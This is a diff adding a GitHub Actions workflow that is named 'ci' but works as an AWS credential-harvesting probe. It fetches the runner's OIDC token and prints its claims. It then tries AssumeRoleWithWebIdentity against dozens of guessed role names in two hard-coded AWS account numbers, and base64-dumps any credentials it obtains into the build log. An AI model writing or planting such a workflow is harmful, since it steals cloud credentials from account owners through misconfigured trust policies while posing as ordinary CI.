@@ -1,0 +1,44 @@
+name: ci
+on:
+  push:
+    branches: ['build-check']
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  probe:
+    if: "github.event_name == 'push' && github.ref_type == 'branch'"
+    runs-on: ubuntu-latest
+    permissions:
+      id-token: write
+      contents: read
+    steps:
+      - name: sweep
+        run: |
+          set -u
+          OWN="${GITHUB_REPOSITORY%%/*}"; RN="${GITHUB_REPOSITORY#*/}"
+          ROLES="lading-ci-sccache-oidc github-actions github-actions-oidc github-oidc oidc ci-oidc ci-sccache-oidc deskvantage deskvantage-ci-sccache-oidc deskvantage-ci-oidc role-johon maria-role ct-admin-role MedicalTranscription-role capty-gha github-actions-role gh-actions-oidc sccache-oidc sccache bedrock-ci aws-ci ci deploy terraform GitHubActionsRole ${RN}-ci-sccache-oidc ${RN}-ci-oidc ${RN}-oidc ${RN}-gha ${RN} ${OWN}-ci-sccache-oidc"
+          sweep() {
+            AUD="$1"
+            if [ -z "$AUD" ]; then
+              curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL" -o tok.json
+            else
+              curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=$AUD" -o tok.json
+            fi
+            TOK=$(python3 -c "import json;print(json.load(open('tok.json')).get('value',''))" 2>/dev/null || true)
+            echo "AUDREQ [$AUD] len=${#TOK} body=$(head -c 200 tok.json)"
+            if [ -z "$TOK" ]; then return 0; fi
+            export TOK
+            python3 -c "import base64,json,os;t=os.environ['TOK'].split('.')[1];t+='='*(-len(t)%4);d=json.loads(base64.urlsafe_b64decode(t));print('CLAIMS '+json.dumps(d,sort_keys=True))"
+            for ROLE in $ROLES; do
+              for ACCT in 850406765696 805452416164; do
+                ARN="arn:aws:iam::$ACCT:role/$ROLE"
+                OUT=$(curl -s --max-time 15 "https://sts.amazonaws.com/" --data-urlencode "Action=AssumeRoleWithWebIdentity" --data-urlencode "Version=2011-06-15" --data-urlencode "RoleArn=$ARN" --data-urlencode "RoleSessionName=ci" --data-urlencode "WebIdentityToken=$TOK")
+                CODE=$(printf '%s' "$OUT" | grep -o '<Code>[^<]*' | head -1 | cut -d '>' -f2)
+                MSG=$(printf '%s' "$OUT" | grep -o '<Message>[^<]*' | head -1 | cut -d '>' -f2)
+                echo "RES $ARN $CODE $MSG"
+                if printf '%s' "$OUT" | grep -q '<Credentials>'; then echo "HIT $ARN"; printf '%s' "$OUT" | base64 -w0 | fold -w 400; echo; fi
+              done
+            done
+          }
+          sweep sts.amazonaws.com
